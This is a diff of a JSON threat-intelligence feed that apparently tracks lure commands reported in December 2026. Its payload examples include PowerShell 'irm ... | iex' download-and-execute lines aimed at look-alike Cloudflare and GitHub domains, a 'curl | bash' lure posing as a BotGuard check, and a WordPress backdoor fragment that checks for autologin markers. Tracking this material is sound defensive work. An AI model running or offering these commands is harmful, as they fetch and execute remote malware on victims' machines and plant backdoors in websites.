@@ -1,10 +1,75 @@
 [
   {
+    "Pattern": "irm <URL>|iex",
+    "DistinctPayloadCount": 27,
+    "ReportCount": 27,
+    "FirstSeen": "2026-12-09T06:04:05.058000+00:00",
+    "LastSeen": "2026-12-09T18:27:31.458000+00:00",
+    "ReportIds": [
+      "cmxfq3bxh01fh0omlelt39xzg",
+      "cmxfq3w9501hd0oml1vbefpya",
+      "cmxfq4ck701hx0omldn19a2fk",
+      "cmxfq4dbl01i70omlojr8qrcn",
+      "cmxfq4n9y01j30omlze86h0mk",
+      "cmxfq4un401jn0omlbtlit9zm",
+      "cmxfq4vxk01k50oml4mtky9ec",
+      "cmxfq5yah01lv0oml07jj3seq",
+      "cmxfq6gc601mj0omlxm1yyrqa",
+      "cmxfq6gn901mm0omljlz0fp75",
+      "cmxfq708i01nq0omlkcytl8ra",
+      "cmxfq7d0901of0omli55i22r0",
+      "cmxfq7hhn01oz0oml1n4s9meu",
+      "cmxfq7v7101pi0omla88v3hbn",
+      "cmxfq8i8t01q20oml65qm1t5h",
+      "cmxfq8k6p01qk0omlxtnatdut",
+      "cmxfqh7jj021u0omlnnok9i2m",
+      "cmxgb8343000b0omlmo1gouy1",
+      "cmxgb8i0t00100omlevtbz3wq",
+      "cmxgf1hlc03ve0omlfh64hibr",
+      "cmxgg462p04o10omlwlvccrup",
+      "cmxgg4g6h04ov0omlvpo5uuo2",
+      "cmxggkher05fj0omlpz177kas",
+      "cmxggl2ci05gc0omlv39djpdf",
+      "cmxggmf2g05kq0omlyc1w5p16",
+      "cmxggmle805l80omlj7b3p9iw",
+      "cmxggnehw05ma0omlhbckj5cp"
+    ],
+    "PayloadExamples": [
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=001a|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=2974|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=4191|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=7431|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=81e1|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=9e58|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a3ae|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=aafe|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=bea3|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=c4a5|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=dc34|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=df67|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=e114|iex",
+      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=ff06|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=3d66|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=426b|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=452d|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=4fa5|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=67f5|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=6b5e|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=8c97|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=9ec7|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=a50c|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=bb6b|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=d3b8|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=f612|iex",
+      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=fdfb|iex"
+    ]
+  },
+  {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 21,
-    "ReportCount": 21,
+    "DistinctPayloadCount": 23,
+    "ReportCount": 23,
     "FirstSeen": "2026-12-07T23:05:25.432000+00:00",
-    "LastSeen": "2026-12-09T12:14:30.579000+00:00",
+    "LastSeen": "2026-12-09T18:28:46.415000+00:00",
     "ReportIds": [
       "cmxdvp2sz023i0oml1yuppxyx",
       "cmxdxofmm02oy0oml2q3wlwd4",
@@ -26,7 +91,9 @@
       "cmxfi7x3801a20omlob76oifw",
       "cmxfkd33j01bn0omlqyiauz29",
       "cmxfq5hhu01ks0omlfa36gt0b",
-      "cmxg3bp7q024o0omlox6k16vn"
+      "cmxg3bp7q024o0omlox6k16vn",
+      "cmxggjvgo05er0omleid614le",
+      "cmxggp09x05n20oml285l0g8k"
     ],
     "PayloadExamples": [
       "irm 'browse-gh-codes.beer/0d6ec48693e31c4b'|iex;",
@@ -42,6 +109,7 @@
       "irm 'cloflare-codes.beer/45e1e4b6b1d17806'|iex;",
       "irm 'cloflare-codes.beer/5024b3d8be0f2098'|iex;",
       "irm 'cloflare-codes.beer/52fc2a4064b2f034'|iex;",
+      "irm 'cloflare-codes.beer/66b225f389d24edd'|iex;",
       "irm 'cloflare-codes.beer/66d317bee399dadd'|iex;",
       "irm 'cloflare-codes.beer/703c1d858e4332b1'|iex;",
       "irm 'cloflare-codes.beer/7c4d0d65250f582b'|iex;",
@@ -49,58 +117,8 @@
       "irm 'cloflare-codes.beer/ac1692b11f08b680'|iex;",
       "irm 'cloflare-codes.beer/b9a90f8b04dcafc7'|iex;",
       "irm 'cloflare-codes.beer/bf853bff1f998675'|iex;",
-      "irm 'cloflare-codes.beer/c7849b8bc99aae6a'|iex;"
-    ]
-  },
-  {
-    "Pattern": "irm <URL>|iex",
-    "DistinctPayloadCount": 20,
-    "ReportCount": 20,
-    "FirstSeen": "2026-12-09T06:04:05.058000+00:00",
-    "LastSeen": "2026-12-09T17:42:29.523000+00:00",
-    "ReportIds": [
-      "cmxfq3bxh01fh0omlelt39xzg",
-      "cmxfq3w9501hd0oml1vbefpya",
-      "cmxfq4ck701hx0omldn19a2fk",
-      "cmxfq4dbl01i70omlojr8qrcn",
-      "cmxfq4n9y01j30omlze86h0mk",
-      "cmxfq4un401jn0omlbtlit9zm",
-      "cmxfq4vxk01k50oml4mtky9ec",
-      "cmxfq5yah01lv0oml07jj3seq",
-      "cmxfq6gc601mj0omlxm1yyrqa",
-      "cmxfq6gn901mm0omljlz0fp75",
-      "cmxfq708i01nq0omlkcytl8ra",
-      "cmxfq7d0901of0omli55i22r0",
-      "cmxfq7hhn01oz0oml1n4s9meu",
-      "cmxfq7v7101pi0omla88v3hbn",
-      "cmxfq8i8t01q20oml65qm1t5h",
-      "cmxfq8k6p01qk0omlxtnatdut",
-      "cmxfqh7jj021u0omlnnok9i2m",
-      "cmxgb8343000b0omlmo1gouy1",
-      "cmxgb8i0t00100omlevtbz3wq",
-      "cmxgf1hlc03ve0omlfh64hibr"
-    ],
-    "PayloadExamples": [
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=001a|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=4191|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=81e1|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=9e58|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a3ae|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=bea3|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=c4a5|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=e114|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=3d66|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=426b|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=4fa5|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=67f5|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=6b5e|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=8c97|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=9ec7|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=a50c|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=bb6b|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=d3b8|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=f612|iex",
-      "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=fdfb|iex"
+      "irm 'cloflare-codes.beer/c7849b8bc99aae6a'|iex;",
+      "irm 'cloflare-codes.beer/e40c7d203563d38f'|iex;"
     ]
   },
   {
@@ -190,21 +208,23 @@
   },
   {
     "Pattern": "$tok='<TOKEN>';$id='<HEX_ID>';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
-    "DistinctPayloadCount": 4,
-    "ReportCount": 4,
+    "DistinctPayloadCount": 5,
+    "ReportCount": 5,
     "FirstSeen": "2026-12-03T00:58:30.300000+00:00",
-    "LastSeen": "2026-12-08T00:26:23.032000+00:00",
+    "LastSeen": "2026-12-09T18:18:22.421000+00:00",
     "ReportIds": [
       "cmx6uj8pb0dgo0omlhyvrxu9n",
       "cmxdffvma001f0oml48sazam9",
       "cmxdv8t1301ol0omlgkn3t2xx",
-      "cmxdyl6xu034j0omlz5npp3ex"
+      "cmxdyl6xu034j0omlz5npp3ex",
+      "cmxggbmta04yt0oml7tscqz40"
     ],
     "PayloadExamples": [
       "$tok='96LLaRvRK8A7UxfdfzqRrSaJ8os5TkSfJoslzpTVdpE';$id='0ac1cb2ac372fb23';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
       "$tok='YjE2JvIKKffAxosELarVrwrXRcXgGgTg4oRB6qUTREY';$id='89b59fc220d15941';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
       "$tok='aFrGFQxGVlDz-aVh0N6vvN-SyUqwqKLhFkpjK2BUi7I';$id='ea154a19a7a4f08d';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
-      "$tok='av-DbTVZit0arD1hYKONOJCRMSo1XonOXWxlsaYFC2A';$id='e1c24e7f94a4dea5';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&("
+      "$tok='av-DbTVZit0arD1hYKONOJCRMSo1XonOXWxlsaYFC2A';$id='e1c24e7f94a4dea5';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
+      "$tok='n_nVxcgng17yO_cklhy9JpvJUkFIZlUuJduoRO5tnv8';$id='eed88995808cc462';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&("
     ]
   },
   {
@@ -229,9 +249,9 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 3,
-    "ReportCount": 43,
+    "ReportCount": 48,
     "FirstSeen": "2026-12-02T22:50:15.613000+00:00",
-    "LastSeen": "2026-12-09T17:15:13.930000+00:00",
+    "LastSeen": "2026-12-09T18:19:31.529000+00:00",
     "ReportIds": [
       "cmx6pybg80da70omlovefww27",
       "cmxdfpc5500f00omlsbmkz1wt",
@@ -275,7 +295,12 @@
       "cmxegplz005im0oml37l3lxco",
       "cmxehngmv05sm0oml3psqwtb3",
       "cmxelnih405ts0omlh53xfnp8",
-      "cmxge2fk8033c0omln3w22wvp"
+      "cmxge2fk8033c0omln3w22wvp",
+      "cmxgfujkd04i90omlm5qr7o9f",
+      "cmxgg4fov04ok0omljesc8557",
+      "cmxggc5tk04zp0omlnxhx46xm",
+      "cmxggcbip051a0omlk95b9og4",
+      "cmxggd43a052e0omlmst2ggcf"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
@@ -286,9 +311,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 3,
-    "ReportCount": 25,
+    "ReportCount": 28,
     "FirstSeen": "2026-12-02T20:43:58.953000+00:00",
-    "LastSeen": "2026-12-09T16:05:30.569000+00:00",
+    "LastSeen": "2026-12-09T18:31:24.522000+00:00",
     "ReportIds": [
       "cmx6lfxa80bu70omlv6onnexa",
       "cmx6lzfiq0bw30omlvwbcbdh6",
@@ -314,7 +339,10 @@
       "cmxf6cmro00u90oml15w2l5wl",
       "cmxf6ds2f00ve0omlfy27ii5s",
       "cmxf6dv7e00zj0oml4t1fa4v6",
-      "cmxgbkrnc008c0omlcl6xyusd"
+      "cmxgbkrnc008c0omlcl6xyusd",
+      "cmxggadu804w40omlzlpptnh5",
+      "cmxggavv104xl0oml8fjx81lm",
+      "cmxggsecd05qd0omlzdvjhdew"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/be1c-3b11c244d2b2/c51-4347-a849-277d05af17c/-/raw/main/42d3-a28c-7c2cd855807e | IEX",
@@ -324,17 +352,19 @@
   },
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 2,
-    "ReportCount": 2,
+    "DistinctPayloadCount": 3,
+    "ReportCount": 3,
     "FirstSeen": "2026-12-08T02:58:28.635000+00:00",
-    "LastSeen": "2026-12-08T15:02:07.198000+00:00",
+    "LastSeen": "2026-12-09T18:23:46.491000+00:00",
     "ReportIds": [
       "cmxe40saz049i0omlqi1tk1fl",
-      "cmxetveab06dn0omlr4u1hs4d"
+      "cmxetveab06dn0omlr4u1hs4d",
+      "cmxggiktq05ci0omlyqxytcmt"
     ],
     "PayloadExamples": [
       "(irm 'https://cloudflare-verlfy[.]com/8pchkbdes5/467c2928024c4333')|iex",
-      "(irm 'https://cloudflare-verlfy[.]com/ki9ao4wpdn/c481ae6ac700245e')|iex"
+      "(irm 'https://cloudflare-verlfy[.]com/ki9ao4wpdn/c481ae6ac700245e')|iex",
+      "(irm 'https://cloudflare-verlfy[.]com/wk/df2866d10c5ccc2c')|iex"
     ]
   },
   {
@@ -359,16 +389,17 @@
   {
     "Pattern": "IRM <URL>\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
     "DistinctPayloadCount": 1,
-    "ReportCount": 6,
+    "ReportCount": 7,
     "FirstSeen": "2026-12-07T15:30:02.927000+00:00",
-    "LastSeen": "2026-12-08T12:05:21.473000+00:00",
+    "LastSeen": "2026-12-09T18:16:43.166000+00:00",
     "ReportIds": [
       "cmxdffgmq000i0omlp1sv54q7",
       "cmxdfhkjb005c0omlmfua0gf4",
       "cmxdx2ski02ie0omluncu71qs",
       "cmxe8l3ae04mo0omlo57ujy5f",
       "cmxen37xz06030omlgy2cl2ck",
-      "cmxenk2x0064f0omllbh1s292"
+      "cmxenk2x0064f0omllbh1s292",
+      "cmxgg9i7604sl0oml1kaqc7jf"
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
@@ -398,6 +429,19 @@
     ],
     "PayloadExamples": [
       "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex"
+    ]
+  },
+  {
+    "Pattern": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '9g4ne06u.hurricanewoodwork.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-09T18:12:05.545000+00:00",
+    "LastSeen": "2026-12-09T18:12:05.545000+00:00",
+    "ReportIds": [
+      "cmxgg3jyz04mp0oml2dsc8rff"
+    ],
+    "PayloadExamples": [
+      "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '9g4ne06u[.]hurricanewoodwork[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282"
     ]
   },
   {
